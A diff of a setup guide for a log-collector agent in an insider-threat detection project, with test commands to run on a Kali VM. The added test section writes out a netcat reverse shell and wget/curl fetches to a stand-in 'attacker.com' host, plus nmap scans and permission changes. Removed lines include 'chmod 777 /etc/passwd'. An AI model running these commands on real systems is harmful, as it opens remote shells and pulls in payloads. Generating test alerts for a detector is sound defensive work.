@@ -1,103 +1,86 @@
-# Enhanced SOC Collector - Deployment Guide
+# Log Collector Setup Guide
 
 ## 🚀 Quick Start
 
-### On Your Main Machine (API Server)
+### Terminal 1: Start the API Server
 
-1. **Start the InSight API:**
+On your main machine:
 ```bash
 cd d:\TheLobe\Projects\insight-xai-insider-threat-detection
 python -m uvicorn insight.api.main:app --host 0.0.0.0 --port 8000
 ```
 
-2. **Monitor incoming logs:**
+### Terminal 2: Run Log Collector on Remote Device
+
+On Kali VM (or any Linux device):
 ```bash
-# In another terminal
+python scripts/log_collector_agent.py \
+  --host <YOUR_MAIN_PC_IP> \
+  --port 8000 \
+  --device-id "kali-vm-01"
+```
+
+**Parameters:**
+- `--host`: IP of your main PC (where API is running)
+- `--port`: API port (default: 8000)
+- `--device-id`: Name for this device (shows in logs)
+
+---
+
+## 🎯 Test High-Risk Commands
+
+Run these on Kali to trigger HIGH/CRITICAL alerts:
+
+### 1. Port Scan (Risk: 90 - HIGH)
+```bash
+nmap -sV localhost
+```
+
+### 2. Permission Abuse (Risk: 92 - CRITICAL)
+```bash
+chmod 777 /tmp/test
+```
+
+### 3. Reverse Shell (Risk: 95 - CRITICAL)
+```bash
+nc -e /bin/bash attacker.com 4444
+```
+
+### 4. SSH Key Generation (Risk: 75 - HIGH)
+```bash
+ssh-keygen -t rsa -N '' -f /tmp/id_rsa
+```
+
+### 5. Data Exfiltration (Risk: 70)
+```bash
+wget http://attacker.com/payload.sh
+curl http://attacker.com/data.zip
+```
+
+---
+
+## 📊 Query Results
+
+**Get high-risk events:**
+```bash
 curl http://localhost:8000/api/logs/high-risk?threshold=75
 ```
 
----
-
-### On Kali VM (Remote Collector)
-
-1. **Copy the script to Kali:**
+**Query by device:**
 ```bash
-scp scripts/enhanced_soc_collector.py root@kali:/opt/insight/
-```
-
-2. **Run the collector:**
-```bash
-python /opt/insight/enhanced_soc_collector.py \
-  --device-id "kali-vm-01" \
-  --host 192.168.29.60 \
-  --port 8000 \
-  --interval 30
+curl http://localhost:8000/api/logs/query?device_id=kali-vm-01&limit=10
 ```
 
 ---
 
-## 🎯 Testing Attack Scenarios
+## 🔍 What Gets Collected
 
-### Scenario 1: Detect NMAP Scan (CRITICAL)
-
-**On Kali VM:**
-```bash
-nmap -sV 192.168.1.0/24
-```
-
-**Expected Result:**
-- Command captured from bash history
-- Severity: **CRITICAL**
-- Event type: `command_executed`
-- Appears immediately in logs
-
----
-
-### Scenario 2: Detect Privilege Escalation (HIGH)
-
-**On Kali VM:**
-```bash
-sudo chmod 777 /etc/passwd
-```
-
-**Expected Result:**
-- Captured as HIGH severity
-- Alerts SOC of potential privilege escalation attempt
-
----
-
-### Scenario 3: Detect Port Scan Pattern
-
-**On Kali VM:**
-```bash
-# Generate TCP connections to multiple ports
-for port in {1..20}; do
-  timeout 1 curl http://192.168.1.100:$port 2>/dev/null &
-done
-```
-
-**Expected Result:**
-- Network anomaly detector identifies scan pattern
-- CRITICAL severity alert
-- Shows number of ports and range
-
----
-
-### Scenario 4: Detect Failed SSH Attempts (Via Logs)
-
-The system automatically captures failed login attempts from journalctl.
-
----
-
-## 📊 Key Improvements Over Old System
-
-| Issue | Before | After |
-|-------|--------|-------|
-| **Nmap Detection** | ❌ Not logged | ✅ Captured in bash history |
-| **Log Repetition** | ❌ 1-hour window = duplicates | ✅ Cursor-based incremental |
-| **System Noise** | ❌ ~500 noisy logs/cycle | ✅ ~50 relevant logs/cycle |
-| **Attack Visibility** | ❌ Logs only | ✅ Commands + Network + Privileges |
-| **Deduplication** | ❌ No dedup | ✅ SHA256 hash tracking |
+✅ **System Logs**: journalctl, auth.log, syslog  
+✅ **Commands**: bash history, executed commands  
+✅ **Authentication**: sudo, ssh, login attempts  
+✅ **File Changes**: chmod, chown, file modifications  
+✅ **Network**: connections, port activity  
+❌ **Filtered Out**: Kernel noise, system processes, routine tasks
 | **State Tracking** | ❌ Fresh each run | ✅ Persistent state (/tmp/insight_agent_state.json) |
 
 ---
